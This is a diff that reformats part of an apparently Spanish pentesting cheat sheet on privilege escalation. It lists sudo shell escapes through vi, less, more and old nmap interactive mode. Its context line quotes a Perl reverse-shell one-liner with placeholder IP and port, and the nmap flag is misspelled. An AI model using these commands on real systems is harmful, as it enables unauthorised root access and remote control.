@@ -59,27 +59,31 @@ perl -e 'use Socket;$i="<[IP]>";$p=<[PORT]>;socket(S,PF_INET,SOCK_STREAM,getprot
 
 -----------------------------
 
-`sudo vi`
-
-`:shell`
-
------------------------------
-
-`sudo less file.txt`
-
-`!bash`
+```
+sudo vi
+:shell
+```
 
 -----------------------------
 
-`sudo more long_file.txt`
+```
+sudo less file.txt
+!bash
+```
 
-`!bash`
+-----------------------------
+
+```
+sudo more long_file.txt
+!bash
+```
 
 -----------------------------
 
 En versiones de la 2.02 a la 5.21 de nmap:
 
-`nmap --iteractive`
-
-`!sh`
+```
+nmap --iteractive
+!sh
+```
 
